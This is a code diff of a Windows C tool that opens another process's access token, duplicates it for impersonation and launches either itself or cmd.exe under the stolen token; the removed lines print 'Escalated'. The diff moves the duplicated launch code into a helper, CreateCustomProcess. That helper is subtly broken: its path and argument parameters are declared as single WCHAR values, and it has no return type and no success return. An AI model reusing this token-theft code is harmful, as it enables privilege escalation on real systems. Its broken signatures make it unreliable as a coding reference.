@@ -81,6 +81,30 @@ HANDLE GetAccessToken(DWORD pid)
 	return AccessToken;
 }
 
+CreateCustomProcess(HANDLE token, WCHAR path, int isArg, WCHAR arg)
+{
+	STARTUPINFO si;
+	PROCESS_INFORMATION pi;
+	ZeroMemory(&si, sizeof(STARTUPINFO));
+	ZeroMemory(&pi, sizeof(PROCESS_INFORMATION));
+	si.cb = sizeof(si);
+	BOOL ret;
+
+	HMODULE adbLib = LoadLibrary("advapi32.dll");
+	BOOL(*CreateProcessWithTokenWPtr)
+	(HANDLE, DWORD, LPCWSTR, LPWSTR, DWORD, LPVOID, LPCWSTR, LPSTARTUPINFOW, LPPROCESS_INFORMATION) = GetProcAddress(adbLib, "CreateProcessWithTokenW");
+	
+	ret = (*CreateProcessWithTokenWPtr)(token, LOGON_NETCREDENTIALS_ONLY, path, isArg ? arg : NULL, CREATE_NEW_CONSOLE, NULL, NULL, &si, &pi);
+
+	if (!ret)
+	{
+		DWORD lastError;
+		lastError = GetLastError();
+		wprintf(L"CreateProcessWithTokenW: %d\n", lastError);
+		return 1;
+	}
+}
+
 int main(int argc, WCHAR **argv)
 {
 #undef main
@@ -163,7 +187,6 @@ int main(int argc, WCHAR **argv)
 
 	// Retrieves the remote process token.
 	HANDLE pToken = GetAccessToken(pid);
-	int rett = GetLastError();
 
 	//These are required to call DuplicateTokenEx.
 	SECURITY_IMPERSONATION_LEVEL seImpersonateLevel = SecurityImpersonation;
@@ -201,59 +224,15 @@ int main(int argc, WCHAR **argv)
 
 	if (argc < 2)
 	{
-		STARTUPINFO si;
-		PROCESS_INFORMATION pi;
-		ZeroMemory(&si, sizeof(STARTUPINFO));
-		ZeroMemory(&pi, sizeof(PROCESS_INFORMATION));
-		si.cb = sizeof(si);
-		BOOL ret;
-
-		HMODULE adbLib = LoadLibrary("advapi32.dll");
 		WCHAR exe[2048];
-		ZeroMemory(exe, 2048);
+		ZeroMemory(exe, sizeof(exe));
 		GetModuleFileNameExW(GetCurrentProcess(), 0, exe, sizeof(exe) - 1);
-		BOOL(*CreateProcessWithTokenWPtr)
-		(HANDLE, DWORD, LPCWSTR, LPWSTR, DWORD, LPVOID, LPCWSTR, LPSTARTUPINFOW, LPPROCESS_INFORMATION) = GetProcAddress(adbLib, "CreateProcessWithTokenW");
-		ret = (*CreateProcessWithTokenWPtr)(pNewToken, LOGON_NETCREDENTIALS_ONLY, exe, L"-A -B", CREATE_NEW_CONSOLE, NULL, NULL, &si, &pi);
-		//CreateProcessWithTokenW(pNewToken, LOGON_NETCREDENTIALS_ONLY, L"C:\\Windows\\System32\\cmd.exe", NULL, CREATE_NEW_CONSOLE, NULL, NULL, &si, &pi);
-		if (!ret)
-		{
-			DWORD lastError;
-			lastError = GetLastError();
-			wprintf(L"CreateProcessWithTokenW: %d\n", lastError);
-			return 1;
-		}
-		else
-		{
-			printf("Escalated");
-		}
+		CreateCustomProcess(pNewToken, exe, 1, L"-A -B");
 	}
-	else 
+	else
 	{
-		STARTUPINFO si;
-		PROCESS_INFORMATION pi;
-		ZeroMemory(&si, sizeof(STARTUPINFO));
-		ZeroMemory(&pi, sizeof(PROCESS_INFORMATION));
-		si.cb = sizeof(si);
-		BOOL ret;
-
-		HMODULE adbLib = LoadLibrary("advapi32.dll");
 		WCHAR exe[] = L"C:\\windows\\system32\\cmd.exe";
-		BOOL(*CreateProcessWithTokenWPtr)
-		(HANDLE, DWORD, LPCWSTR, LPWSTR, DWORD, LPVOID, LPCWSTR, LPSTARTUPINFOW, LPPROCESS_INFORMATION) = GetProcAddress(adbLib, "CreateProcessWithTokenW");
-		ret = (*CreateProcessWithTokenWPtr)(pNewToken, LOGON_NETCREDENTIALS_ONLY, exe, L"-A -B", CREATE_NEW_CONSOLE, NULL, NULL, &si, &pi);
-		//CreateProcessWithTokenW(pNewToken, LOGON_NETCREDENTIALS_ONLY, L"C:\\Windows\\System32\\cmd.exe", NULL, CREATE_NEW_CONSOLE, NULL, NULL, &si, &pi);
-		if (!ret)
-		{
-			DWORD lastError;
-			lastError = GetLastError();
-			wprintf(L"CreateProcessWithTokenW: %d\n", lastError);
-			return 1;
-		}
-		else
-		{
-			printf("Escalated");
-		}
+		CreateCustomProcess(pNewToken, exe, 0, L"");
 	}
 	return 0;
 }
